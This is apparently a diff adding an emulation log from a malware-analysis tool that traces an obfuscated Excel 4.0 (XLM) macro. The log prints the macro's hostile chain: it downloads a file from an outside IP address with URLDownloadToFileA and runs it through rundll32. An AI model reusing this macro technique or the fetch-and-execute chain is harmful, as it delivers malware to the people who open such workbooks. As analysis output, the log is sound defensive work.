@@ -1,0 +1,22 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: Doc1!AD8
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: Doc1!AD8
+XLM:AD14                                         , FullEvaluation    , FORMULA.FILL("rundll32 ",AD15)
+XLM:AD16                                         , FullEvaluation    , AE14()
+XLM:AE14                                         , FullEvaluation    , FORMULA.FILL(",DllR",AE15)
+XLM:AE16                                         , FullEvaluation    , AJ4()
+XLM:AJ4                                          , FullEvaluation    , "File"
+XLM:AJ5                                          , FullEvaluation    , "DownloadTo"
+XLM:AJ6                                          , FullEvaluation    , "URL"
+XLM:AJ7                                          , FullEvaluation    , AF14()
+XLM:AF14                                         , FullEvaluation    , FORMULA.FILL("URLMon",AF15)
+XLM:AF16                                         , FullEvaluation    , AJ19()
+XLM:AJ19                                         , FullEvaluation    , "egisterServer"
+XLM:AJ20                                         , FullEvaluation    , AL19()
+XLM:AL19                                         , HostAction        , CALL("URLMon","URLDownloadToFileA","JJCCBB",0,"http://185.212.47.84/22.gif","..\rieuro.vnt",0)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://185.212.47.84/22.gif","..\rieuro.vnt",0) -> 0 [PartialEvaluation]
+XLM:AL20                                         , FullEvaluation    , AF17()
+XLM:AF17                                         , FullEvaluation    , AF20()
+XLM:AF20                                         , HostAction        , EXEC("rundll32 ..\rieuro.vnt,DllRegisterServer")
+XLM:AF20                                         , FullEvaluation    , 0
+XLM:AF21                                         , End               , HALT()
